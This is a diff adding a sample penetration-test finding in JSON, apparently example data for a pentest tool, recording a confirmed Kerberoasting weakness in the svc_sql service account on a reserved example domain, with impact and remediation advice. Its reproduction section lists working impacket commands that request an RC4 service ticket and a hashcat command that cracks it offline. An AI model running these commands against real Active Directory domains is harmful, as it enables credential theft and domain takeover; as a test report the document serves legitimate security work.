@@ -1,0 +1,77 @@
+{
+  "id": "FIND-003",
+  "title": "Kerberoasting - svc_sql account uses weak password (RC4 TGS)",
+  "severity": "high",
+  "type": "kerberoast",
+  "status": "confirmed",
+  "tested_at": "2026-04-20",
+  "cvss_estimate": "8.8 (High)",
+  "engagement_id": "sample-internal-001",
+  "target": {
+    "domain": "corp.example.internal",
+    "dc_ip": "192.168.99.10",
+    "spn_account": "svc_sql",
+    "spn": "MSSQLSvc/db01.corp.example.internal:1433",
+    "scope_ref": "in_scope.hosts[*].dc01.corp.example.internal"
+  },
+  "hypothesis_id": "HYP-INT-001",
+  "oracle_result": {
+    "verdict": "confirmed",
+    "vuln_type": "kerberoast",
+    "matched_signals": [
+      {
+        "id": "signal-a",
+        "category": "required",
+        "value": true,
+        "evidence": "spn_enumeration.spn_accounts has 3 service accounts with SPNs"
+      },
+      {
+        "id": "signal-b",
+        "category": "required",
+        "value": true,
+        "evidence": "tgs_request.tgs_obtained = 1 valid TGS; ticket_hash starts with $krb5tgs$23$ (RC4-HMAC, etype=23)"
+      },
+      {
+        "id": "signal-c",
+        "category": "required",
+        "value": true,
+        "evidence": "offline_crack.cracked = [{sam_account_name: svc_sql, plaintext_redacted: 'Sp***!2018'}]; duration_s=1820"
+      }
+    ],
+    "false_positive_guards_passed": true,
+    "evaluated_at": "2026-04-20T04:32:00Z"
+  },
+  "reproduction": {
+    "setup": [
+      "Test account: {LOW_PRIV_USER}@corp.example.internal (provided by client, see engagement.json test_accounts)",
+      "Wordlist: rockyou.txt + best64.rule (industry baseline)"
+    ],
+    "requests": [
+      {
+        "step": 1,
+        "description": "Enumerate SPN-holding accounts",
+        "tool": "impacket-GetUserSPNs",
+        "command": "GetUserSPNs.py -dc-ip 192.168.99.10 corp.example.internal/{LOW_PRIV_USER}:{LOW_PRIV_PASSWORD}",
+        "expected": "List includes svc_sql (MSSQLSvc/db01...:1433)"
+      },
+      {
+        "step": 2,
+        "description": "Request TGS for svc_sql",
+        "tool": "impacket-GetUserSPNs",
+        "command": "GetUserSPNs.py -dc-ip 192.168.99.10 corp.example.internal/{LOW_PRIV_USER}:{LOW_PRIV_PASSWORD} -request-user svc_sql -outputfile tgs.hash",
+        "expected": "tgs.hash contains a $krb5tgs$23$*svc_sql$... line (RC4-HMAC ticket)"
+      },
+      {
+        "step": 3,
+        "description": "Offline crack",
+        "tool": "hashcat",
+        "command": "hashcat -m 13100 -a 0 tgs.hash /usr/share/wordlists/rockyou.txt -r best64.rule --potfile-disable",
+        "expected": "Plaintext recovered in <2000s (here: ~30min on a single RTX 4090)"
+      }
+    ]
+  },
+  "impact": "Any low-privileged domain user can obtain RC4-HMAC TGS tickets for SPN-holding accounts and crack them offline. svc_sql's recovered password grants direct authentication to the MSSQL instance on db01; if svc_sql is also a member of `Domain Admins` (verify via BloodHound), this is a full domain compromise path. The 2018-vintage password pattern strongly suggests `pwdLastSet` has not been rotated in 7+ years.",
+  "remediation": "1) Migrate svc_sql to a **gMSA** (Group Managed Service Account) — passwords auto-rotate every 30 days with 256-bit entropy. 2) If gMSA migration is blocked, set a 25+ character random password and configure `msDS-SupportedEncryptionTypes` to AES-only (0x18) on the account, removing RC4 fallback. 3) Audit all SPN-holding accounts via `GetUserSPNs.py -outputfile spns.txt` and review `pwdLastSet`. 4) Enable SIEM alerting on Event ID 4769 with Ticket Encryption Type = 0x17 (RC4) — most legitimate traffic in modern AD is AES.",
+  "post_exploit_link": "See examples/sample_engagement/findings/FIND-003_sample_kerberoast.json -> if user runs /post-exploit sample-internal-001 FIND-003, pivot_mapper.sh would graph svc_sql's accessible MSSQL databases (documentation only, no execution).",
+  "note": "This is a SAMPLE finding for corp.example.internal (RFC 6761 reserved special-use). The kerberoast_oracle requires signal-a + signal-b + signal-c all true; if offline_crack.executed=false this would remain `inconclusive` and pt-refine would advance to Tier 2 (extended wordlist). Engagement RoE explicitly permits Kerberoasting (see engagement.json allowed_actions)."
+}
